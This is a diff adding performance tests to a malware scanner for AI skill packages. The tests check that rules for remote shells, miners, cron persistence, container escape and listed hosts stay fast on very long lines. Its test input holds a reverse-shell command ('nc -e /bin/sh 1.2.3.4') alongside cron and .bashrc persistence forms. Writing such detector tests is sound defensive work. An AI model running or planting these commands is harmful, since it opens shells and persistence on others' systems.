@@ -480,3 +480,32 @@ def test_1_35_0_the_floor_of_a_new_reading_honours_the_time_limit():
     with contextlib.suppress(TimeLimit):
         package_sources.occurrences(package)
     assert time.perf_counter() - started < seconds + 2 * BUDGET_SECONDS
+
+
+HOSTILE_2_0_0 = [("a.ps1", "{}", "https://"), ("etc/cron.d/x", "* * * * * root {}", "a."), ("etc/cron.d/x", "* * * * * root {}", "$a"), ("a.sh", "echo 'A={}!' >> ~/.bashrc", "$a"),
+                 ("Dockerfile", "FROM x\nCMD [{}]", '\\"'), ("Dockerfile", "FROM x\nRUN {}", "["), ("a.bat", "{}", "a/"), ("a.md", "{}", "a."), ("a.md", "{}", "a.ngrok.io ")]
+
+
+@pytest.mark.parametrize(("name", "form", "token"), HOSTILE_2_0_0, ids=[f"{name}-{at}" for at, (name, _form, _token) in enumerate(HOSTILE_2_0_0)])
+def test_2_0_0_the_rules_on_attacks_and_servers_read_a_line_once(name, form, token):
+    """Each of these took the time of a square, or ended in a recursion error, while the rules were built."""
+    from spellwarden_scan.rules import container_way_out, drop_hosts, miner, persistence, remote_shell, skill_servers
+
+    line = form.replace("{}", (token * (60_000 // len(token)))) + " nc -e /bin/sh 1.2.3.4 5 xmrig crontab docker mcp add"
+    for module in (container_way_out, drop_hosts, miner, persistence, remote_shell, skill_servers):
+        package = Package.build({"SKILL.md": b"# x\n", name: line.encode()})
+        started = time.perf_counter()
+        list(module.hits(package))
+        assert time.perf_counter() - started < BUDGET_SECONDS, module.__name__
+
+
+def test_2_0_0_a_long_line_is_compared_with_the_listed_addresses_once():
+    from spellwarden_scan import advisories, indicators
+
+    listed = advisories.Advisories([advisories.Advisory("x_SWA-2026-0001", "x", frozenset({advisories.Member(3, "host:tools.example")}))])
+    for token in ("a.", "https://", "git@", "github:", "a/", "tools.example ", "%2e", "https://a@"):
+        line = token * (N // len(token)) + "tools.example"
+        started = time.perf_counter()
+        listed.in_text([line], bare=True)
+        list(indicators.of_line(line, bare=False))
+        assert time.perf_counter() - started < 3 * BUDGET_SECONDS, token
